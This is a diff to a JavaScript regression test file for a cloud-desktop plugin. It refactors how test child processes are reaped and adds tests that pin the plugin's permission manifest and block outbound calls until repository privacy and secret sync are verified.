@@ -15674,10 +16066,11 @@ test('v0.5.11 Group 3 (P0-3 + P0-4 + P1-C real Worker + P2 cross-process cancel)
       const cleanWorkerEnv = { ...process.env, CLOUDDIVE_PLUGIN_HOME: home3c };
       delete cleanWorkerEnv.CINDY_GHOST_ID;
       delete cleanWorkerEnv.CLOUDDIVE_WORKER_NO_AUTOSTART;
-      const workerChild = spawn(process.execPath, [path.join(PLUGIN_DIR, 'node', 'worker.cjs')], {
+      const workerProc = spawnManagedChild(process.execPath, [path.join(PLUGIN_DIR, 'node', 'worker.cjs')], {
         env: cleanWorkerEnv,
         stdio: ['pipe', 'pipe', 'pipe'],
       });
+      const workerChild = workerProc.child;
       let rpcSeq = 0;
       const pendingRpc = new Map();
       let stdoutBuf = '';
@@ -15749,32 +16142,12 @@ test('v0.5.11 Group 3 (P0-3 + P0-4 + P1-C real Worker + P2 cross-process cancel)
         const cancelFilesAfterTimeout = fs.existsSync(cancelDir3c) ? fs.readdirSync(cancelDir3c) : [];
         assert.equal(cancelFilesAfterTimeout.length, 1, 'Uncertain ETIMEDOUT acquire MUST still persist disk cancel tombstone via real Worker');
       } finally {
-        if (workerChild && workerChild.exitCode === null && workerChild.signalCode === null) {
-          const exitP = new Promise((resolve) => {
-            if (workerChild.exitCode !== null || workerChild.signalCode !== null) return resolve();
-            workerChild.once('close', () => resolve());
-            workerChild.once('exit', () => resolve());
-          });
-          try { workerChild.kill('SIGTERM'); } catch {}
-          let tmr = null;
-          try {
-            const done = await Promise.race([
-              exitP.then(() => true),
-              new Promise((resolve) => { tmr = setTimeout(() => resolve(false), 1000); }),
-            ]);
-            if (!done && workerChild.exitCode === null && workerChild.signalCode === null) {
-              try { workerChild.kill('SIGKILL'); } catch {}
-              await exitP;
-            }
-          } finally {
-            if (tmr) clearTimeout(tmr);
-          }
-        }
+        await workerProc.reap(1000);
         fs.rmSync(home3c, { recursive: true, force: true });
       }
     }
 
-    // ---- 3d (P2 + v0.5.13 P2-2 bounded child termination & reaping in finally): TWO independent Node child processes
+    // ---- 3d (P2 + v0.5.13 P2-2 + v0.6.0 bounded child termination & reaping in finally): TWO independent Node child processes
     //     truly verifying cross-process disk cancel file effectiveness with deterministic READY_WAITING sync handshake! ----
     {
       const home3d = fs.mkdtempSync(path.join(os.tmpdir(), 'cd-v511-3d-xproc-'));
@@ -15784,31 +16157,8 @@ test('v0.5.11 Group 3 (P0-3 + P0-4 + P1-C real Worker + P2 cross-process cancel)
       const readySignalFile = path.join(home3d, 'holder-ready');
       const contenderWaitingFile = path.join(home3d, 'contender-waiting');
       const releaseSignalFile = path.join(home3d, 'holder-release');
-      const spawnedChildren = [];
-      const terminateAndReapChild = async (child, graceMs = 1000) => {
-        if (!child || child.exitCode !== null || child.signalCode !== null) return;
-        const exitPromise = new Promise((resolve) => {
-          if (child.exitCode !== null || child.signalCode !== null) return resolve();
-          child.once('close', () => resolve());
-          child.once('exit', () => resolve());
-        });
-        try { child.kill('SIGTERM'); } catch {}
-        let killTimer = null;
-        try {
-          const exitedGracefully = await Promise.race([
-            exitPromise.then(() => true),
-            new Promise((resolve) => {
-              killTimer = setTimeout(() => resolve(false), graceMs);
-            }),
-          ]);
-          if (!exitedGracefully && child.exitCode === null && child.signalCode === null) {
-            try { child.kill('SIGKILL'); } catch {}
-            await exitPromise;
-          }
-        } finally {
-          if (killTimer) clearTimeout(killTimer);
-        }
-      };
+      const spawnedProcs = [];
+      let handshakeTimer = null;
       try {
         // Child Process 1: acquires _kv.lock, signals ready, waits for release file, writes cross-process cancel for targetLockId, then releases lock!
         const holderScript = `
@@ -15857,8 +16207,9 @@ test('v0.5.11 Group 3 (P0-3 + P0-4 + P1-C real Worker + P2 cross-process cancel)
           })();
         `;
 
-        const p1 = spawn(process.execPath, ['-e', holderScript], { stdio: ['ignore', 'pipe', 'pipe'] });
-        spawnedChildren.push(p1);
+        const proc1 = spawnManagedChild(process.execPath, ['-e', holderScript], { stdio: ['ignore', 'pipe', 'pipe'] });
+        spawnedProcs.push(proc1);
+        const p1 = proc1.child;
         let p1Out = '';
         let p1Err = '';
         p1.stdout.on('data', (d) => { p1Out += d.toString('utf8'); });
@@ -15872,8 +16223,9 @@ test('v0.5.11 Group 3 (P0-3 + P0-4 + P1-C real Worker + P2 cross-process cancel)
         assert.ok(fs.existsSync(readySignalFile), `Child Process 1 must acquire lock (stderr=${p1Err})`);
 
         // Launch Child Process 2 (independent OS process!) to contend on _kv.lock
-        const p2 = spawn(process.execPath, ['-e', contenderScript], { stdio: ['ignore', 'pipe', 'pipe'] });
-        spawnedChildren.push(p2);
+        const proc2 = spawnManagedChild(process.execPath, ['-e', contenderScript], { stdio: ['ignore', 'pipe', 'pipe'] });
+        spawnedProcs.push(proc2);
+        const p2 = proc2.child;
         let p2Out = '';
         let resolveReadyWaiting;
         const readyWaitingPromise = new Promise((resolve) => { resolveReadyWaiting = resolve; });
@@ -15882,23 +16234,24 @@ test('v0.5.11 Group 3 (P0-3 + P0-4 + P1-C real Worker + P2 cross-process cancel)
           if (p2Out.includes('READY_WAITING')) resolveReadyWaiting(true);
         });
 
-        // Deterministic handshake: wait until Child Process 2 explicitly signals READY_WAITING from its retry-wait loop!
+        // Deterministic handshake with bounded deadline and cleared timer!
         const handshakeOk = await Promise.race([
           readyWaitingPromise,
-          new Promise((resolve) => setTimeout(() => resolve(false), 5000)),
+          new Promise((resolve) => { handshakeTimer = setTimeout(() => resolve(false), 5000); }),
         ]);
+        if (handshakeTimer) { clearTimeout(handshakeTimer); handshakeTimer = null; }
         assert.equal(handshakeOk, true, 'Child Process 2 MUST emit READY_WAITING from acquireKvLock retry-wait loop');
         assert.ok(fs.existsSync(contenderWaitingFile), 'Contender READY_WAITING file handshake must exist');
 
         // ONLY AFTER deterministic READY_WAITING handshake, trigger Child Process 1 to write disk cancel file & release lock!
         fs.writeFileSync(releaseSignalFile, 'go');
 
-        const [code1, code2] = await Promise.all([
-          new Promise((r) => p1.on('close', r)),
-          new Promise((r) => p2.on('close', r)),
+        const [exit1, exit2] = await Promise.all([
+          proc1.waitForExit(8000),
+          proc2.waitForExit(8000),
         ]);
-        assert.equal(code1, 0, `Child Process 1 failed: ${p1Err}`);
-        assert.equal(code2, 0);
+        assert.equal(exit1.code, 0, `Child Process 1 failed: ${p1Err}`);
+        assert.equal(exit2.code, 0);
         const res1 = JSON.parse(p1Out.trim());
         const p2JsonLine = p2Out.trim().split('\n').filter((l) => l.trim() && l.trim() !== 'READY_WAITING').pop();
         const res2 = JSON.parse(p2JsonLine);
@@ -15907,8 +16260,9 @@ test('v0.5.11 Group 3 (P0-3 + P0-4 + P1-C real Worker + P2 cross-process cancel)
         assert.equal(res2.code, 'KV_LOCK_CANCELLED', 'Child Process 2 MUST detect cross-process disk cancel file and exit with KV_LOCK_CANCELLED');
         assert.equal((await vaultMod.inspectKvLock({ pluginHome: home3d })).locked, false, 'Zero leftover _kv.lock after cross-process cancellation');
       } finally {
-        for (const child of spawnedChildren) {
-          await terminateAndReapChild(child, 1000);
+        if (handshakeTimer) clearTimeout(handshakeTimer);
+        for (const proc of spawnedProcs) {
+          await proc.reap(1000);
         }
         fs.rmSync(home3d, { recursive: true, force: true });
       }
@@ -15947,6 +16301,7 @@ test('v0.5.11 Group 4 (P0-5 + P1-C duplicate-id conflict quarantine): gate.clear
       pendingClear: { clearSeq: 1, minKeyGen: 2 },
     };
     const hGate = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-g05',
@@ -15984,6 +16339,7 @@ test('v0.5.11 Group 4 (P0-5 + P1-C duplicate-id conflict quarantine): gate.clear
     let kvPuts = 0;
     let workerCalls = 0;
     const hExtra = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         ai_key_push_gates: { default: { clearSeq: 1, minKeyGen: 2, lastVerifiedKeyGen: 1, nextIssuedKeyGen: 2, [badField]: badVal, blocked: false, pendingClear: null } },
@@ -16007,6 +16363,7 @@ test('v0.5.11 Group 4 (P0-5 + P1-C duplicate-id conflict quarantine): gate.clear
   {
     let gwCalls = 0;
     const hSameGen = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-dupsg',
@@ -16053,6 +16410,7 @@ test('v0.5.11 Group 4 (P0-5 + P1-C duplicate-id conflict quarantine): gate.clear
   {
     let gwCalls = 0;
     const hDiffGen = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-dupdg',
@@ -16288,7 +16646,7 @@ test('v0.5.12 Group 1 (P0-2 GitHub opUp full-status integrity pre-check): missin
           return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
         }
         if (u.includes('cs-new-main-18866.app.github.dev/status')) {
-          return { ok: true, status: 200, body: JSON.stringify({ ok: true, cpus: 4, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'b-mb', modeEpoch: 1 } }) };
+          return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'cs-new-main', repo: 'octo/gh512', ready: true, cpus: 4, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'b-mb', modeEpoch: 1 } }) };
         }
         if (u.includes('cs-new-main-18866.app.github.dev/runtime/mode')) {
           return { ok: true, status: 200, body: JSON.stringify({ ok: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'b-mb', modeEpoch: 1 } }) };
@@ -16380,6 +16738,7 @@ test('v0.5.12 Group 2 (P0-7 latch-first + per-obligation KV try/catch isolation)
       const revokePayloads = [];
 
       const h = createBrainHarness({
+        legacyPrivateRepoMeta: true,
         strictKvLock: true,
         kvInitial: kvStore,
         kvFetchOverride: async (init) => {
@@ -16581,6 +16940,7 @@ test('v0.5.12 Group 2 (P0-7 latch-first + per-obligation KV try/catch isolation)
       const revokePayloads = [];
 
       const h = createBrainHarness({
+        legacyPrivateRepoMeta: true,
         strictKvLock: true,
         kvInitial: kvStore,
         kvFetchOverride: async (init) => {
@@ -16783,6 +17143,7 @@ test('v0.5.12 Group 3 (P1-1 targeted deleted-B settlement & contract doc alignme
       let h = null;
       let injectedLateOb = false;
       h = createBrainHarness({
+        legacyPrivateRepoMeta: true,
         kvInitial: {
           default_backend: 'cnb',
           defaultProfileId: 'p-p11',
@@ -16955,6 +17316,7 @@ test('v0.5.12 Group 4 (P1-3 MAX_SAFE_INTEGER counter overflow protection): gate 
     let kvPuts = 0;
     let workerKeyOps = 0;
     const h = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial,
       kvFetchOverride: async (init) => {
         if (init.method === 'PUT') kvPuts += 1;
@@ -16979,6 +17341,7 @@ test('v0.5.12 Group 4 (P1-3 MAX_SAFE_INTEGER counter overflow protection): gate 
     let kvPuts = 0;
     let pushCalls = 0;
     const hInj = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-hinj',
@@ -17084,6 +17447,7 @@ test('v0.5.13 Group 1 (Unique P0 baseline reuse + unconditional +1 continuity ac
     let revokeIdx = 0;
 
     const h = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-v513-p0',
@@ -17429,6 +17793,7 @@ test('v0.5.13 Group 2 (P1-1 final GET /kv failure preserves prior per-obligation
       };
 
       const h = createBrainHarness({
+        legacyPrivateRepoMeta: true,
         strictKvLock: true,
         kvInitial: kvStore,
         kvFetchOverride: async (init) => {
@@ -17633,6 +17998,7 @@ test('v0.5.13 Group 3 (P1-2 cloud-mode only deleted-B settlement leaves unrevoke
     ],
   ]) {
     const h = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-p12',
@@ -17675,6 +18041,7 @@ test('v0.5.13 Group 3 (P1-2 cloud-mode only deleted-B settlement leaves unrevoke
     ['filtered-deleted-B-unsettled', { list: [{ sn: 'sn-B', slug: 'acme/p12', branch: 'main', status: 'deleted', business_id: '' }], total: 1, has_more: false, filtered: true }],
   ]) {
     const hNeg = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-p12',
@@ -17713,5 +18080,8524 @@ test('v0.5.13 Group 3 (P1-2 cloud-mode only deleted-B settlement leaves unrevoke
     assert.equal(rNeg.ok, true);
     assert.ok(hNeg.getKv().pending_ai_revocations['p-p12'], `[${negLabel}] Obligation MUST stay unsettled`);
     assert.equal(rNeg.result.revocation.unrevokedOffline.some((x) => x.profile === 'p-p12'), true, `[${negLabel}] Unsettled obligation MUST still report unrevokedOffline`);
+  }
+});
+
+
+// ============================================================================
+// v0.6.0 Regression Suites (Groups 1–8): One-Step Auto-Bootstrap, Strict
+// Security & Template Gates, Cross-VM Fencing, Hot/Cold Speedup & UI Slimming
+// ============================================================================
+
+test('v0.6.0 Group 1: ghost.json zero permission expansion (deep-equal to v0.5.13 baseline), tool param schema, readSecretsReadiness strict validation, and readPluginHomeSummary degraded health', async () => {
+  const manifest = readJson('ghost.json');
+  const FROZEN_V0513_NETWORK = {
+    hosts: ['api.cnb.cool', 'api.github.com', '*.cnb.run', '*.app.github.dev'],
+    secrets: [
+      {
+        key: 'cnb_token',
+        label: 'CNB 访问令牌 (CNB_TOKEN)',
+        source: 'user',
+        hint: '在 cnb.cool/profile/token 创建：到期选永久有效、资源范围选「全部」，下方授权范围每行把最右边一列点满即可（介意删除可跳过 *-delete 项）。',
+        url: 'https://cnb.cool/profile/token',
+        inject: { header: 'Authorization', format: 'Bearer {value}', hosts: ['api.cnb.cool'] },
+      },
+      {
+        key: 'github_token',
+        label: 'GitHub 凭证（仅 GitHub 后端使用，优先复用本机 gh）',
+        source: 'gh-cli',
+        hint: '仅在使用 GitHub Codespaces 后端时需要（使用 CNB 后端请留空，且勿触发 GitHub 登录）。本机已登录 gh CLI 时自动复用；未登录时可在折叠区填入含 repo 与 codespace 权限的备用 PAT。',
+        url: 'https://github.com/settings/tokens/new?scopes=repo,codespace&description=CloudDive',
+        inject: { header: 'Authorization', format: 'Bearer {value}', hosts: ['api.github.com'] },
+      },
+      {
+        key: 'clouddive_api_token',
+        label: 'CloudDive 网关口令 (CLOUDDIVE_API_TOKEN)',
+        source: 'user',
+        hint: '与私有运行仓密钥中的 CLOUDDIVE_API_TOKEN 一致（至少 16 位），用于鉴权访问云桌面网关。',
+        inject: { header: 'Authorization', format: 'Bearer {value}', hosts: ['*.cnb.run', '*.app.github.dev'] },
+      },
+    ],
+  };
+  const FROZEN_V0513_PREVIEW = { hosts: ['*.cnb.run', '*.app.github.dev', 'localhost'] };
+  const FROZEN_V0513_SECRET_BINDINGS = [
+    {
+      key: 'cnb_git_token',
+      label: 'CNB Git 同步令牌（建仓与改配）',
+      methods: ['cnb/bootstrap_repo', 'cnb/sync_secrets', 'cnb/patch_spec'],
+      hint: '在设置页保存 CNB 访问令牌时自动同步写入，仅在私有仓初始化、密钥同步与调整 .cnb.yml 核数时按方法临时注入。',
+      url: 'https://cnb.cool/profile/token',
+    },
+    {
+      key: 'gateway_sync_token',
+      label: '网关口令同步副本 (CLOUDDIVE_API_TOKEN)',
+      methods: ['cnb/sync_secrets', 'github/sync_secrets'],
+      hint: '在设置页保存或生成网关口令时自动同步写入，仅用于一键初始化向私有仓同步 CLOUDDIVE_API_TOKEN。',
+    },
+    {
+      key: 'archive_key',
+      label: '加密存档密钥 (CLOUDDIVE_ARCHIVE_KEY)',
+      methods: ['cnb/sync_secrets', 'github/sync_secrets'],
+      hint: '用于加密云桌面持久化快照，一键初始化时自动生成并同步至私有仓密钥（不会覆盖已有不同密钥）。',
+    },
+    {
+      key: 'github_sync_pat',
+      label: 'GitHub 备用 PAT 同步副本（可选）',
+      methods: ['github/sync_secrets'],
+      hint: '仅在未使用本机 gh 登录且保存了备用 PAT 时，用于向 GitHub Codespaces 写入密钥。',
+      url: 'https://github.com/settings/tokens/new?scopes=repo,codespace&description=CloudDive',
+    },
+  ];
+  assert.deepStrictEqual(manifest.network, FROZEN_V0513_NETWORK, 'ghost.json network MUST be field-by-field deep-equal to v0.5.13');
+  assert.deepStrictEqual(manifest.preview, FROZEN_V0513_PREVIEW, 'ghost.json preview MUST be field-by-field deep-equal to v0.5.13');
+  assert.deepStrictEqual(manifest.node?.secretBindings, FROZEN_V0513_SECRET_BINDINGS, 'ghost.json node.secretBindings MUST be field-by-field deep-equal to v0.5.13');
+
+  // Verify new optional parameters on clouddive_up & clouddive_ui_action
+  const upProps = manifest.tools.find((t) => t.name === 'clouddive_up')?.parameters?.properties || {};
+  assert.equal(upProps.autoBootstrap?.type, 'boolean');
+  assert.equal(upProps.createNew?.type, 'boolean');
+  assert.equal(upProps.owner?.type, 'string');
+  const uiActionProps = manifest.tools.find((t) => t.name === 'clouddive_ui_action')?.parameters?.properties || {};
+  assert.equal(uiActionProps.repo?.type, 'string');
+  assert.equal(uiActionProps.branch?.type, 'string');
+  assert.equal(uiActionProps.autoBootstrap?.type, 'boolean');
+  assert.equal(uiActionProps.createNew?.type, 'boolean');
+  assert.equal(uiActionProps.owner?.type, 'string');
+
+  // readSecretsReadiness strictness: missing key, duplicate key, non-boolean saved/hostAvailable MUST yield available=false
+  const fullValidSecrets = [
+    { key: 'cnb_token', saved: true },
+    { key: 'cnb_git_token', saved: true },
+    { key: 'github_token', saved: false, hostAvailable: false },
+    { key: 'github_sync_pat', saved: false },
+    { key: 'clouddive_api_token', saved: true },
+    { key: 'gateway_sync_token', saved: true },
+    { key: 'archive_key', saved: true },
+  ];
+  for (const [label, badSecrets] of [
+    ['missing-key', fullValidSecrets.slice(0, 6)],
+    ['duplicate-key', [...fullValidSecrets, { key: 'cnb_token', saved: false }]],
+    ['non-boolean-saved', fullValidSecrets.map((s) => (s.key === 'cnb_token' ? { ...s, saved: 'yes' } : s))],
+    ['non-boolean-hostAvailable', fullValidSecrets.map((s) => (s.key === 'github_token' ? { ...s, hostAvailable: 'gh' } : s))],
+  ]) {
+    const hBadSec = createBrainHarness({
+      kvInitial: { default_backend: 'cnb', profiles: [] },
+      secretsInitial: badSecrets,
+      fetchHandler: async () => ({ ok: true, status: 200, body: '{}' }),
+      nodeHandler: async () => ({ ok: true, result: { ok: true, initialized: true, vaultHealthy: true, scopes: [] } }),
+    });
+    const docRes = await hBadSec.callTool('clouddive_manage', { operation: 'doctor' });
+    assert.equal(docRes.resMsg.ok, true);
+    assert.equal(docRes.resMsg.result.secretsEndpointAvailable, false, `[${label}] malformed /secrets MUST yield secretsEndpointAvailable:false`);
+    assert.equal(docRes.resMsg.result.secrets.cnb_token, false, `[${label}] malformed /secrets MUST NOT trust saved flags`);
+  }
+
+  // readPluginHomeSummary on missing node worker OR worker error -> vaultHealthy:false, probeOk:false
+  const hNoWorker = createBrainHarness({
+    disableNodeWorker: true,
+    kvInitial: { default_backend: 'cnb', profiles: [] },
+    secretsInitial: fullValidSecrets,
+    fetchHandler: async () => ({ ok: true, status: 200, body: '{}' }),
+  });
+  const docNoW = await hNoWorker.callTool('clouddive_manage', { operation: 'doctor' });
+  assert.equal(docNoW.resMsg.ok, true);
+  assert.equal(docNoW.resMsg.result.pluginHome?.vaultHealthy, false, 'Missing cindy.node MUST yield vaultHealthy:false');
+  assert.equal(docNoW.resMsg.result.pluginHome?.probeOk, false, 'Missing cindy.node MUST yield probeOk:false');
+
+  const hErrWorker = createBrainHarness({
+    kvInitial: { default_backend: 'cnb', profiles: [] },
+    secretsInitial: fullValidSecrets,
+    fetchHandler: async () => ({ ok: true, status: 200, body: '{}' }),
+    nodeHandler: async (req) => {
+      if (req.method === 'plugin/home_status') throw new Error('worker crashed');
+      return { ok: true, result: {} };
+    },
+  });
+  const docErrW = await hErrWorker.callTool('clouddive_manage', { operation: 'doctor' });
+  assert.equal(docErrW.resMsg.result.pluginHome?.vaultHealthy, false, 'Worker error MUST yield vaultHealthy:false');
+  assert.equal(docErrW.resMsg.result.pluginHome?.probeOk, false, 'Worker error MUST yield probeOk:false');
+});
+
+test('v0.6.0 Group 2: sequential verifyPrivateRepo before listRunningWorkspaces, unified outbound gate (doctor/uiState/cardAction/bg-sync/unbound-repo/CNB missing-branch/createNew conflict/unverified manual profile)', async () => {
+  const rpcOf = (h, method, params) =>
+    new Promise((resolve) => {
+      const ch = new h.FakeBroadcastChannel('clouddive-plugin-v1');
+      const reqId = `v60-g2-${Date.now()}-${Math.random()}`;
+      ch.onmessage = (ev) => { if (ev.data?.type === 'rpc-reply' && ev.data.reqId === reqId) resolve(ev.data); };
+      ch.postMessage({ type: 'rpc-call', reqId, method, params });
+    });
+
+  // 1. Sequential verifyPrivateRepo BEFORE listRunningWorkspaces across CNB + GitHub:
+  //    public, unknown visibility, 401/403, network timeout, and hanging check -> 0 list, 0 gateway, 0 create, 0 ticket!
+  for (const backend of ['cnb', 'github']) {
+    const repo = backend === 'cnb' ? 'acme/sec-repo' : 'octo/sec-repo';
+    const metaUrl = backend === 'cnb' ? `https://api.cnb.cool/${repo}` : `https://api.github.com/repos/${repo}`;
+    for (const [mode, responder] of [
+      ['public', async () => ({ ok: true, status: 200, body: JSON.stringify(backend === 'cnb' ? { visibility_level: 'Public' } : { private: false }) })],
+      ['unknown', async () => ({ ok: true, status: 200, body: '{}' })],
+      ['403', async () => ({ ok: false, status: 403, body: JSON.stringify({ message: 'Forbidden' }) })],
+      ['timeout', async () => { throw new Error('ETIMEDOUT network timeout'); }],
+    ]) {
+      let listCalls = 0;
+      let createCalls = 0;
+      let gwCalls = 0;
+      const h = createBrainHarness({
+        kvInitial: {
+          default_backend: backend,
+          defaultProfileId: 'p-sec',
+          profiles: [{ id: 'p-sec', label: 'Sec', backend, repo, branch: 'main', port: 18866 }],
+        },
+        fetchHandler: async (req) => {
+          const u = String(req.url || '');
+          if (u === metaUrl) return responder();
+          if (u.includes('/workspace/list') || u.includes('/codespaces')) {
+            if (req.method === 'POST') createCalls += 1;
+            else listCalls += 1;
+            return { ok: true, status: 200, body: '{}' };
+          }
+          if (u.includes('.cnb.run') || u.includes('.app.github.dev')) {
+            gwCalls += 1;
+            return { ok: true, status: 200, body: '{}' };
+          }
+          return { ok: true, status: 200, body: '{}' };
+        },
+      });
+      const rUp = await h.callTool('clouddive_up', { profile: 'p-sec', openViewer: false });
+      assert.equal(rUp.resMsg.ok, false, `[${backend}:${mode}] opUp MUST reject`);
+      assert.equal(listCalls, 0, `[${backend}:${mode}] MUST perform 0 list calls`);
+      assert.equal(createCalls, 0, `[${backend}:${mode}] MUST perform 0 create calls`);
+      assert.equal(gwCalls, 0, `[${backend}:${mode}] MUST perform 0 gateway/ticket calls`);
+
+      // opDoctor on privacy failure MUST return redacted local checks with 0 list/gateway/ticket!
+      const rDoc = await h.callTool('clouddive_manage', { operation: 'doctor', profile: 'p-sec' });
+      assert.equal(rDoc.resMsg.ok, true, `[${backend}:${mode}] doctor returns structured report`);
+      assert.equal(listCalls, 0, `[${backend}:${mode}] doctor on privacy failure MUST perform 0 list calls`);
+      assert.equal(gwCalls, 0, `[${backend}:${mode}] doctor on privacy failure MUST perform 0 gateway/ticket calls`);
+      assert.equal(rDoc.resMsg.result.ok, false, `[${backend}:${mode}] doctor ok MUST be false when privacy check fails`);
+      assert.equal(rDoc.resMsg.result.checks.some((c) => c.id === 'repo_privacy' && c.ok === false), true);
+    }
+
+    // Hanging verifyPrivateRepo proves listRunningWorkspaces is NEVER started in parallel before privacy resolves!
+    let releaseHang;
+    const hangPromise = new Promise((resolve) => { releaseHang = resolve; });
+    let listWhileHanging = 0;
+    const hHang = createBrainHarness({
+      kvInitial: {
+        default_backend: backend,
+        defaultProfileId: 'p-hang',
+        profiles: [{ id: 'p-hang', label: 'Hang', backend, repo, branch: 'main', port: 18866 }],
+      },
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u === metaUrl) return hangPromise;
+        if (u.includes('/workspace/list') || u.includes('/codespaces')) {
+          listWhileHanging += 1;
+          return { ok: true, status: 200, body: '{}' };
+        }
+        return { ok: true, status: 200, body: '{}' };
+      },
+    });
+    const upP = hHang.callTool('clouddive_up', { profile: 'p-hang', openViewer: false });
+    await new Promise((r) => setTimeout(r, 30));
+    assert.equal(listWhileHanging, 0, `[${backend}:hanging] list MUST NOT be called while verifyPrivateRepo is pending`);
+    releaseHang({ ok: true, status: 200, body: JSON.stringify(backend === 'cnb' ? { visibility_level: 'Public' } : { private: false }) });
+    const hangRes = await upP;
+    assert.equal(hangRes.resMsg.ok, false);
+    assert.equal(listWhileHanging, 0, `[${backend}:hanging] list MUST remain 0 after public rejection`);
+  }
+
+  // 2. pendingSecretsSync blocks opUiState, opDoctor, opUp, ui/sync_preferences & syncRunningProfilesHybridAndAi with 0 outbound!
+  {
+    let outboundCalls = 0;
+    const hPend = createBrainHarness({
+      kvInitial: {
+        default_backend: 'github',
+        defaultProfileId: 'gh-pend',
+        hybrid_mode_enabled: true,
+        profiles: [
+          {
+            id: 'gh-pend',
+            label: 'GH Pending',
+            backend: 'github',
+            repo: 'octo/gh-pend',
+            repoStableId: '99101',
+            branch: 'main',
+            port: 18866,
+            pendingSecretsSync: {
+              required: true,
+              repoStableId: '99101',
+              items: { apiToken: 'pending', archiveKey: 'pending' },
+              credentialSource: 'global-vault',
+              secretsUrl: 'https://github.com/octo/gh-pend/settings/secrets/codespaces',
+            },
+          },
+        ],
+      },
+      fetchHandler: async () => {
+        outboundCalls += 1;
+        return { ok: true, status: 200, body: '{}' };
+      },
+    });
+    const uiSt = await hPend.callTool('clouddive_ui_state', {});
+    assert.equal(uiSt.resMsg.ok, true);
+    assert.equal(uiSt.resMsg.result.structuredContent.pendingSecretsSync?.required, true);
+    assert.equal(outboundCalls, 0, 'opUiState on pendingSecretsSync MUST perform 0 outbound calls');
+
+    const docPend = await hPend.callTool('clouddive_manage', { operation: 'doctor', profile: 'gh-pend' });
+    assert.equal(docPend.resMsg.ok, true);
+    assert.equal(docPend.resMsg.result.ok, false);
+    assert.equal(docPend.resMsg.result.checks.some((c) => c.id === 'outbound_gate' && c.code === 'SECRETS_SYNC_PENDING'), true);
+    assert.equal(outboundCalls, 0, 'opDoctor on pendingSecretsSync MUST perform 0 outbound calls');
+
+    const prefPend = await rpcOf(hPend, 'ui/sync_preferences', {});
+    assert.equal(prefPend.ok, true);
+    assert.equal(outboundCalls, 0, 'ui/sync_preferences on pendingSecretsSync MUST perform 0 outbound calls');
+
+    const hybPend = await rpcOf(hPend, 'ui/sync_hybrid_and_ai', { profile: 'gh-pend', syncMode: true, syncAi: false });
+    assert.equal(hybPend.ok, true);
+    assert.equal(outboundCalls, 0, 'syncRunningProfilesHybridAndAi on pendingSecretsSync MUST perform 0 outbound calls');
+  }
+
+  // 3. handleCardAction: stale/drifted/deleted profile or changed sn/baseUrl -> rejected with 0 gateway/ticket!
+  {
+    let gwBaseUrl = 'https://biz-card1-18866.cnb.run';
+    let liveSn = 'sn-card-1';
+    let ticketCalls = 0;
+    let cardGwCalls = 0;
+    const hCard = createBrainHarness({
+      kvInitial: {
+        default_backend: 'cnb',
+        defaultProfileId: 'p-card',
+        profiles: [{ id: 'p-card', label: 'Card', backend: 'cnb', repo: 'acme/card', repoStableId: 'id-card-1', branch: 'main', port: 18866 }],
+      },
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u === 'https://api.cnb.cool/acme/card') {
+          return { ok: true, status: 200, body: JSON.stringify({ id: 'id-card-1', visibility_level: 'Private', default_branch: 'main' }) };
+        }
+        if (u.startsWith('https://api.cnb.cool/workspace/list')) {
+          const biz = gwBaseUrl.replace('https://', '').replace('-18866.cnb.run', '');
+          return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: liveSn, slug: 'acme/card', branch: 'main', status: 'running', business_id: biz }] }) };
+        }
+        if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, resolution: '1920x1080' }) };
+        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ sn: liveSn, repo: 'acme/card', resolution: '1920x1080', cpus: 4 }) };
+        if (u.endsWith('/viewer-ticket')) {
+          ticketCalls += 1;
+          return { ok: true, status: 200, body: JSON.stringify({ viewerPath: '/viewer/index.html?ticket=tk-card' }) };
+        }
+        if (u.includes('.cnb.run')) {
+          cardGwCalls += 1;
+          return { ok: true, status: 200, body: JSON.stringify({ ok: true }) };
+        }
+        return { ok: true, status: 200, body: '{}' };
+      },
+    });
+    const upCard = await hCard.callTool('clouddive_up', { profile: 'p-card', openViewer: false }, 'call-card-1');
+    assert.equal(upCard.resMsg.ok, true);
+    const prevTickets = ticketCalls;
+    cardGwCalls = 0;
+
+    // 3a: Live baseUrl / sn changed on platform -> card click MUST reject with 0 new ticket/gateway!
+    gwBaseUrl = 'https://biz-card2-18866.cnb.run';
+    await hCard.emitHost({ type: 'card-action', clickId: 'clk-1', callId: 'call-card-1', actionId: 'open_viewer:call-card-1' });
+    assert.equal(ticketCalls, prevTickets, 'Changed baseUrl MUST block card open_viewer ticket mint');
+    assert.equal(cardGwCalls, 0);
+
+    // 3b: Profile repoStableId drifted in /kv -> card click MUST reject before listing/gateway!
+    gwBaseUrl = 'https://biz-card1-18866.cnb.run';
